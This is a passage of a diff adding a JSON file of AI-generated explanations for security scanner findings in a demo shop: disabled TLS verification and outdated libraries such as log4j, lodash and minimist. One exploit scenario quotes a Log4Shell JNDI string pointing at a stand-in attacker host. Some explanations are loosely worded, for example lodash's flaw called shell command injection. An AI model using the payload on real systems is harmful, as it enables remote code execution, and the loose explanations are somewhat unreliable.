+        "exploit_scenario": "An attacker positioned on the network path between the web service and the shop API (e.g., via DNS spoofing, ARP poisoning, or compromised network infrastructure) can intercept the HTTPS request. Since the application does not validate the certificate, the attacker can present a self-signed or fraudulent certificate, allowing them to decrypt the traffic, steal credentials/data, and potentially inject malicious responses back to the user.",
+        "finding_id": "6824fe3676d53237fca5145065fb58d00ab942f0e8de92aab180519f694099b2",
+        "fix_guidance": "Change `rejectUnauthorized: false` to `true` (which is the default behavior) in the `https.Agent` configuration. If using self-signed certificates in a private environment, instead of disabling verification, you should provide the trusted CA certificate to the agent using the `ca` option. Example: `const shopApi = new https.Agent({ keepAlive: true, rejectUnauthorized: true, ca: fs.readFileSync('path/to/ca.crt') });`",
+        "impact": "By setting `rejectUnauthorized: false`, the application fails to verify the identity of the server it connects to. This makes the connection vulnerable to Man-in-the-Middle (MitM) attacks, where an attacker can intercept, read, or modify sensitive data (such as catalogue information or orders) transmitted between the web service and the shop API.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "d00e924537a7f95b5ce5febfe15f2578cae9b2b7fa70ad91cb4a8532df458997",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CWE-295",
+          "https://cwe.mitre.org/data/definitions/295.html"
+        ],
+        "schema_version": "1.0",
+        "summary": "TLS certificate verification is disabled in the HTTPS agent configuration."
+      },
+      "finding_id": "6824fe3676d53237fca5145065fb58d00ab942f0e8de92aab180519f694099b2",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SCA-001": {
+      "explanation": null,
+      "finding_id": "251f0b45212c1d3c7c200a03946ace0bb7e6f90a28f75cc18a1b7c9099d8b8c1",
+      "reason": "the provider failed: ProviderError",
+      "status": "unavailable"
+    },
+    "GT-SCA-002": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An application using 'requests' to make outbound calls through a proxy server sends a request. Because of the vulnerability in version 2.30.0, the library fails to properly strip the Proxy-Authorization header when the request is redirected or handled in certain ways. An attacker monitoring the destination server's logs or intercepting the redirected request would see the proxy's authentication credentials in the headers.",
+        "finding_id": "96a7cf1dd7a3f77eaa5708b2578079239db10d21197e9906800ed9553cf9926d",
+        "fix_guidance": "Upgrade the 'requests' library to version 2.31.0 or later in the 'demo-shop/services/shop-api/requirements.block.txt' file. This version includes a fix to ensure that Proxy-Authorization headers are correctly handled and not leaked to destination servers.",
+        "impact": "An attacker who can intercept traffic or observe proxy logs could gain access to sensitive credentials. If the application uses a proxy with authentication, the Proxy-Authorization header (which contains the proxy's username and password) might be forwarded to the destination server instead of being stripped, leading to credential exposure.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "c2accdc4a0bdbf26f041da681fdbc8d7ebd7a564305401ca09ffca85c5cd44bc",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CVE-2023-32681",
+          "CWE-200",
+          "GHSA-j8r2-6x86-q33q",
+          "https://cwe.mitre.org/data/definitions/200.html",
+          "https://github.com/advisories/GHSA-j8r2-6x86-q33q",
+          "https://nvd.nist.gov/vuln/detail/CVE-2023-32681",
+          "https://osv.dev/vulnerability/CVE-2023-32681",
+          "https://osv.dev/vulnerability/GHSA-j8r2-6x86-q33q"
+        ],
+        "schema_version": "1.0",
+        "summary": "The 'requests' library version 2.30.0 is vulnerable to an unintended leak of the Proxy-Authorization header."
+      },
+      "finding_id": "96a7cf1dd7a3f77eaa5708b2578079239db10d21197e9906800ed9553cf9926d",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SCA-003": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker provides a specially crafted XML input to the application. If the application uses lxml to parse this input and subsequently renders parts of the content (such as attributes or text nodes) into an HTML page without proper sanitization, the malicious script embedded in the XML will execute in the browsers of users viewing that page.",
+        "finding_id": "54fc1ae3e081d04b06042e7dd1fad4147b490bfea2c6cd445630458dca7e2302",
+        "fix_guidance": "Update the lxml library to version 4.6.3 or later in the requirements.txt file. It is recommended to use a dependency management tool to ensure that all sub-dependencies are also updated and to verify the fix in a staging environment.",
+        "impact": "An attacker could potentially execute malicious scripts in the context of a user's browser. This can lead to session hijacking, unauthorized data access, or defacement of the web application, depending on how the application processes and renders the XML content handled by lxml.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "7be27122fa9e41c4529dd829945a04a610d72c18cac43b146988d787def8caac",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CVE-2021-28957",
+          "CWE-79",
+          "GHSA-jq4v-f5q6-mjqq",
+          "https://cwe.mitre.org/data/definitions/79.html",
+          "https://github.com/advisories/GHSA-jq4v-f5q6-mjqq",
+          "https://nvd.nist.gov/vuln/detail/CVE-2021-28957",
+          "https://osv.dev/vulnerability/CVE-2021-28957",
+          "https://osv.dev/vulnerability/GHSA-jq4v-f5q6-mjqq"
+        ],
+        "schema_version": "1.0",
+        "summary": "The project uses a vulnerable version of the lxml library (4.6.2) which is susceptible to Cross-Site Scripting (XSS)."
+      },
+      "finding_id": "54fc1ae3e081d04b06042e7dd1fad4147b490bfea2c6cd445630458dca7e2302",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SCA-004": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "If the application passes untrusted user input into lodash functions that are internally used to construct shell commands or interact with system processes (specifically related to the prototype pollution or internal property handling in older versions), an attacker could inject malicious shell commands. For example, if a property is manipulated to include shell metacharacters that are later executed by a system call, the command would run.",
+        "finding_id": "626a0daf4bfb6aa2d6ce59177f6a8be94d457a10fa151d70292f139676d49d2f",
+        "fix_guidance": "Update the lodash dependency to version 4.17.21 or higher. You can do this by running 'npm update lodash' or manually updating the version in your package.json and then running 'npm install' to refresh the package-lock.json file.",
+        "impact": "An attacker could potentially execute arbitrary commands on the host operating system with the privileges of the application process. This could lead to full system compromise, unauthorized data access, or a complete denial of service.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "263363450c5c9ea36ec9bb0f35ac4aeaec6ae6c7611bb36d13226e22cef592d0",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CVE-2021-23337",
+          "CWE-94",
+          "GHSA-35jh-r3h4-6jhm",
+          "https://cwe.mitre.org/data/definitions/94.html",
+          "https://github.com/advisories/GHSA-35jh-r3h4-6jhm",
+          "https://nvd.nist.gov/vuln/detail/CVE-2021-23337",
+          "https://osv.dev/vulnerability/CVE-2021-23337",
+          "https://osv.dev/vulnerability/GHSA-35jh-r3h4-6jhm"
+        ],
+        "schema_version": "1.0",
+        "summary": "The project uses a vulnerable version of the lodash library (4.17.20) which is susceptible to command injection."
+      },
+      "finding_id": "626a0daf4bfb6aa2d6ce59177f6a8be94d457a10fa151d70292f139676d49d2f",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SCA-005": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker could provide specially crafted input (e.g., via a URL query string or JSON body) that the application parses using 'minimist'. If the input contains keys like '__proto__', 'constructor', or 'prototype', the library might write these values to the global prototype. Subsequent logic in the application that relies on default object properties could then behave unexpectedly or execute malicious code.",
+        "finding_id": "10dde3eb82ddaca2c92e4ea1e6861fc0bc05f5c7fcc48c06d7e647c72c3a6865",
+        "fix_guidance": "Update the 'minimist' dependency to version 1.2.6 or higher. You can do this by running 'npm update minimist' or manually updating the version in your package.json and then running 'npm install' to refresh the package-lock.json file.",
+        "impact": "Prototype Pollution allows an attacker to inject properties into the base Object.prototype. This can lead to various security issues, including Denial of Service (DoS) by overwriting built-in methods, or potentially Remote Code Execution (RCE) if the polluted properties are later used in sensitive operations like template rendering or object instantiation.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "e9956ff5f212c71435beee6da4ddef6a7911e3938a688121937cc7451a24fa35",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CVE-2021-44906",
+          "CWE-1321",
+          "GHSA-xvch-5gv4-984h",
+          "https://cwe.mitre.org/data/definitions/1321.html",
+          "https://github.com/advisories/GHSA-xvch-5gv4-984h",
+          "https://nvd.nist.gov/vuln/detail/CVE-2021-44906",
+          "https://osv.dev/vulnerability/CVE-2021-44906",
+          "https://osv.dev/vulnerability/GHSA-xvch-5gv4-984h"
+        ],
+        "schema_version": "1.0",
+        "summary": "The project uses a vulnerable version of the 'minimist' library (1.2.5) which is susceptible to Prototype Pollution."
+      },
+      "finding_id": "10dde3eb82ddaca2c92e4ea1e6861fc0bc05f5c7fcc48c06d7e647c72c3a6865",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SCA-006": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker identifies that the application uses the vulnerable Log4j library. They then send a specially crafted string (e.g., via an HTTP header like 'User-Agent', a form field, or any other input that the application logs) containing a JNDI lookup pattern such as '${jndi:ldap://attacker.com/a}'. When Log4j processes this string, it reaches out to the attacker's malicious LDAP server, downloads a compiled Java class, and executes it on the host machine.",
+        "finding_id": "1e517d0da836909448fbf3f70183ca4df4eb95d8b690aaad658de13276a73d08",
+        "fix_guidance": "Update the log4j-core dependency in the pom.xml file to version 2.15.0 or higher. It is recommended to use the latest stable version available to ensure all subsequent security patches are included. After updating the dependency, rebuild the project and verify that the vulnerable version is no longer present in the dependency tree.",
+        "impact": "An attacker can achieve unauthenticated Remote Code Execution (RCE) on the server running this application. This allows the attacker to execute arbitrary commands, install malware, pivot to other systems in the network, or exfiltrate sensitive data, potentially leading to a full system compromise.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "9a196b28d3cae24890773d190fb322b6cdaad4f9433933da215ae5bd5a5fa3c5",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CVE-2021-44228",
+          "CWE-20",
+          "CWE-400",
+          "CWE-502",
+          "CWE-917",
+          "GHSA-jfh8-c2jp-5v3q",
+          "https://cwe.mitre.org/data/definitions/20.html",
+          "https://cwe.mitre.org/data/definitions/400.html",
+          "https://cwe.mitre.org/data/definitions/502.html",
+          "https://cwe.mitre.org/data/definitions/917.html"
+        ],
+        "schema_version": "1.0",
+        "summary": "The project uses a vulnerable version of the log4j-core library (2.14.1) which is susceptible to the Log4Shell remote code execution vulnerability."
+      },
+      "finding_id": "1e517d0da836909448fbf3f70183ca4df4eb95d8b690aaad658de13276a73d08",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SCA-007": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker could exploit this vulnerability by sending a specially crafted request to the application that triggers the flaw in the Spring Framework's bean processing. Because the vulnerability allows for arbitrary code execution, the attacker could gain a shell or execute malicious scripts on the host machine.",
+        "finding_id": "e9db3f2cd85081a5dfe74575853ffa22c6324c71692acdd8a37c4001c2be1c70",
+        "fix_guidance": "Update the spring-beans dependency in the pom.xml file to version 5.3.18 or higher. It is recommended to update all related Spring Framework dependencies to their latest stable versions to ensure consistent security across the application stack.",
+        "impact": "An attacker could achieve Remote Code Execution (RCE) on the server, potentially leading to full system compromise, unauthorized data access, or the ability to execute arbitrary commands with the privileges of the application process.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "2ca3ce3112b3f5930993d0109a96d6dc2b843386b401c17ea3590116d171cb50",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CVE-2022-22965",
+          "CWE-94",
+          "GHSA-36p3-wjmg-h94x",
+          "https://cwe.mitre.org/data/definitions/94.html",
+          "https://github.com/advisories/GHSA-36p3-wjmg-h94x",
+          "https://nvd.nist.gov/vuln/detail/CVE-2022-22965",
+          "https://osv.dev/vulnerability/CVE-2022-22965",
+          "https://osv.dev/vulnerability/GHSA-36p3-wjmg-h94x"
+        ],
+        "schema_version": "1.0",
+        "summary": "The project uses a vulnerable version of spring-beans (5.3.17) susceptible to Remote Code Execution (RCE)."
+      },
+      "finding_id": "e9db3f2cd85081a5dfe74575853ffa22c6324c71692acdd8a37c4001c2be1c70",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SCA-008": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "If the application passes untrusted user input into functions within lodash-es that are susceptible to command injection (specifically those involving template evaluation or shell execution), an attacker could craft a malicious payload. For example, by providing a string containing shell metacharacters, the attacker could trigger the execution of unauthorized system commands.",
+        "finding_id": "651b686f27fde7f4b6d38c0064380f0d4ce83a20e89bf44f4d17dfb04511b8fb",
+        "fix_guidance": "Update the lodash-es dependency to version 4.17.21 or later. You can do this by running 'npm install lodash-es@latest' or manually updating the version in your package.json and then running 'npm install' to update the package-lock.json file.",
+        "impact": "An attacker could potentially execute arbitrary commands on the host system or within the application environment. This could lead to full system compromise, unauthorized data access, or a complete denial of service, depending on the privileges of the process running the application.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "8dbcedcd64f4bf2f9e80a989fb9487fb26b06c0f74821dda051110b2ae4d3779",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CVE-2021-23337",
+          "CWE-94",
+          "GHSA-35jh-r3h4-6jhm",
+          "https://cwe.mitre.org/data/definitions/94.html",
+          "https://github.com/advisories/GHSA-35jh-r3h4-6jhm",
+          "https://nvd.nist.gov/vuln/detail/CVE-2021-23337",
+          "https://osv.dev/vulnerability/CVE-2021-23337",
+          "https://osv.dev/vulnerability/GHSA-35jh-r3h4-6jhm"
+        ],
+        "schema_version": "1.0",
+        "summary": "The project uses a vulnerable version of the lodash-es library (4.17.20) which is susceptible to command injection."
+      },
+      "finding_id": "651b686f27fde7f4b6d38c0064380f0d4ce83a20e89bf44f4d17dfb04511b8fb",
+      "reason": "",
+      "status": "explained"
+    }
+  },
+  "model": {
+    "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+    "name": "gemma4:12b-it-qat"
+  }
+}
